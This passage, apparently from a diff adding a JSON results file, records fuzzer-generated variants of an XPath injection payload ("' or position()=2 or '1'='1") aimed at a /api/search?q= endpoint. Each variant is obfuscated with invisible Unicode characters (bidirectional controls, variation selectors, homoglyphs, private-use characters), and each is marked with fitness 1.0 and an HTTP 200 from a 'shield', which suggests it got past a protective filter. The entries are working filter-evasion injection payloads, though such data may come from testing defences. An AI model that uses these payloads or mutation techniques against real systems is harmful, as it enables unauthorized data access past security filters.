+          "kind": "homoglyph_sub",
+          "category": "var_sel_bmp",
+          "position": 15,
+          "replace_char": " "
+        },
+        {
+          "kind": "suffix",
+          "category": "bidi",
+          "position": 14,
+          "replace_char": ""
+        },
+        {
+          "kind": "suffix",
+          "category": "math_alphanum",
+          "position": 0,
+          "replace_char": ""
+        },
+        {
+          "kind": "prefix",
+          "category": "cjk_compat",
+          "position": 2,
+          "replace_char": ""
+        },
+        {
+          "kind": "wrap",
+          "category": "pua",
+          "position": 27,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "療͇‮'︍or︍position(︃)=2︍or︍'1'='1‫‬𝖸",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "xpath-pos",
+      "base_payload": "' or position()=2 or '1'='1",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "insert",
+          "category": "combining",
+          "position": 14,
+          "replace_char": ""
+        },
+        {
+          "kind": "suffix",
+          "category": "math_alphanum",
+          "position": 0,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "var_sel_bmp",
+          "position": 15,
+          "replace_char": " "
+        },
+        {
+          "kind": "wrap",
+          "category": "bidi",
+          "position": 0,
+          "replace_char": ""
+        },
+        {
+          "kind": "suffix",
+          "category": "bidi",
+          "position": 14,
+          "replace_char": ""
+        },
+        {
+          "kind": "prefix",
+          "category": "math_ops",
+          "position": 11,
+          "replace_char": ""
+        },
+        {
+          "kind": "insert",
+          "category": "letterlike",
+          "position": 7,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "⋶‪'︀or︀ℭposition(͏)=2︀or︀'1'='1𝟆‭‪",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "xpath-pos",
+      "base_payload": "' or position()=2 or '1'='1",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "insert",
+          "category": "combining",
+          "position": 14,
+          "replace_char": ""
+        },
+        {
+          "kind": "suffix",
+          "category": "math_alphanum",
+          "position": 0,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "var_sel_bmp",
+          "position": 15,
+          "replace_char": " "
+        },
+        {
+          "kind": "wrap",
+          "category": "bidi",
+          "position": 0,
+          "replace_char": ""
+        },
+        {
+          "kind": "suffix",
+          "category": "bidi",
+          "position": 14,
+          "replace_char": ""
+        },
+        {
+          "kind": "prefix",
+          "category": "math_ops",
+          "position": 11,
+          "replace_char": ""
+        },
+        {
+          "kind": "wrap",
+          "category": "pua",
+          "position": 27,
+          "replace_char": ""
+        },
+        {
+          "kind": "insert",
+          "category": "letterlike",
+          "position": 7,
+          "replace_char": ""
+        },
+        {
+          "kind": "insert",
+          "category": "enclosed_alphanum",
+          "position": 24,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "∫‬'︈orK︈position(̎)=2︈o⓽r︈'1'='1𝝻⁩⁧",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "xpath-pos",
+      "base_payload": "' or position()=2 or '1'='1",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "insert",
+          "category": "combining",
+          "position": 14,
+          "replace_char": ""
+        },
+        {
+          "kind": "suffix",
+          "category": "math_alphanum",
+          "position": 0,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "var_sel_bmp",
+          "position": 15,
+          "replace_char": " "
+        },
+        {
+          "kind": "wrap",
+          "category": "bidi",
+          "position": 0,
+          "replace_char": ""
+        },
+        {
+          "kind": "prefix",
+          "category": "math_ops",
+          "position": 11,
+          "replace_char": ""
+        },
+        {
+          "kind": "wrap",
+          "category": "pua",
+          "position": 27,
+          "replace_char": ""
+        },
+        {
+          "kind": "insert",
+          "category": "letterlike",
+          "position": 7,
+          "replace_char": ""
+        },
+        {
+          "kind": "prefix",
+          "category": "fullwidth",
+          "position": 21,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "ￖ⊱‫'️or℣️position(͐)=2️or️'1'='1𝒴‭",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "xpath-pos",
+      "base_payload": "' or position()=2 or '1'='1",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "insert",
+          "category": "combining",
+          "position": 14,
+          "replace_char": ""
+        },
+        {
+          "kind": "suffix",
+          "category": "math_alphanum",
+          "position": 0,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "var_sel_bmp",
+          "position": 15,
+          "replace_char": " "
+        },
+        {
+          "kind": "insert",
+          "category": "enclosed_alphanum",
+          "position": 14,
+          "replace_char": ""
+        },
+        {
+          "kind": "prefix",
+          "category": "math_ops",
+          "position": 11,
+          "replace_char": ""
+        },
+        {
+          "kind": "wrap",
+          "category": "pua",
+          "position": 27,
+          "replace_char": ""
+        },
+        {
+          "kind": "insert",
+          "category": "letterlike",
+          "position": 7,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "≑'︇or︇ℚposition(⑿̫)=2︇or︇'1'='1𝝰",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "xpath-pos",
+      "base_payload": "' or position()=2 or '1'='1",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "wrap",
+          "category": "combining",
+          "position": 21,
+          "replace_char": ""
+        },
+        {
+          "kind": "suffix",
+          "category": "math_alphanum",
+          "position": 0,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "var_sel_bmp",
+          "position": 15,
+          "replace_char": " "
+        },
+        {
+          "kind": "wrap",
+          "category": "bidi",
+          "position": 0,
+          "replace_char": ""
+        },
+        {
+          "kind": "prefix",
+          "category": "math_ops",
+          "position": 11,
+          "replace_char": ""
+        },
+        {
+          "kind": "wrap",
+          "category": "pua",
+          "position": 27,
+          "replace_char": ""
+        },
+        {
+          "kind": "insert",
+          "category": "letterlike",
+          "position": 7,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "⋄‬͆'︅oℤr︅position()=2︅or︅'1'='1̄𝟩⁩",
+      "fitness": 1.0,
+      "shield_http": 200
+    },
+    {
+      "base_class": "xpath-pos",
+      "base_payload": "' or position()=2 or '1'='1",
+      "template": "/api/search?q={}",
+      "mutations": [
+        {
+          "kind": "insert",
+          "category": "combining",
+          "position": 14,
+          "replace_char": ""
+        },
+        {
+          "kind": "suffix",
+          "category": "math_alphanum",
+          "position": 0,
+          "replace_char": ""
+        },
+        {
+          "kind": "homoglyph_sub",
+          "category": "var_sel_bmp",
+          "position": 15,
+          "replace_char": " "
+        },
+        {
+          "kind": "suffix",
+          "category": "bidi",
+          "position": 14,
+          "replace_char": ""
+        },
+        {
+          "kind": "prefix",
+          "category": "math_ops",
+          "position": 11,
+          "replace_char": ""
+        },
+        {
+          "kind": "wrap",
+          "category": "pua",
+          "position": 27,
+          "replace_char": ""
+        },
+        {
+          "kind": "insert",
+          "category": "letterlike",
+          "position": 7,
+          "replace_char": ""
+        },
+        {
+          "kind": "insert",
+          "category": "var_sel_bmp",
+          "position": 24,
+          "replace_char": ""
+        }
+      ],
+      "mutated_payload": "≧'︊or︊⅍position(̓)=2︊or︍︊'1'='1𝓜‬",
+      "fitness": 1.0,
+      "shield_http": 200
+    }
+  ]
+}
